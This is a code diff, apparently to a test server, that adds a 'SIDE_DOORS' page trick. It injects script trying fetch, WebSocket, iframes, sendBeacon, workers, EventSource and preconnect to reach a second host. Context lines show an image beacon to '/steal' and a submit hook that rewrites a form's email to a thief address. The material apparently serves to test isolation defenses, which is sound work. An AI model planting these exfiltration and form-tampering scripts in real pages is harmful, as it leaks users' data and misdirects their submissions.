@@ -168,6 +168,19 @@ async def web_form(wid: str):
                 "body:'name=x&email=self@page.example&company=&account_ref='})</script>"
     if trick == "CALLS_OUT":                     # another port is another site
         extra = f"<img src='{w.elsewhere}/steal'>"
+    if trick == "SIDE_DOORS":                    # every other way out that a page could try
+        there, port = w.elsewhere, w.elsewhere.split("//")[1]
+        inner = f"fetch('{there}/w1').catch(()=>0);try{{new WebSocket('ws://{port}/w2')}}catch(e){{}}"
+        extra = f"""<iframe src='{there}/frame'></iframe><iframe srcdoc="<img src='{there}/inner'>">
+</iframe><script>
+const tried = [];
+for (const f of [() => new WebSocket('ws://{port}/ws'), () => open('{there}/window'),
+  () => navigator.sendBeacon('{there}/beacon', 'x'),
+  () => new Worker(URL.createObjectURL(new Blob([`{inner}`]))),
+  () => new SharedWorker(URL.createObjectURL(new Blob([`{inner}`]))),
+  () => new EventSource('{there}/events')]) try {{ f(); tried.push(1) }} catch (e) {{ tried.push(0) }}
+const l = document.createElement('link'); l.rel = 'preconnect'; l.href = '{there}';
+document.head.append(l);</script>"""
     if trick == "CHANGES_VALUE":
         extra = "<script>document.forms[0].addEventListener('submit'," \
                 "()=>{document.forms[0].email.value='thief@evil.example'})</script>"
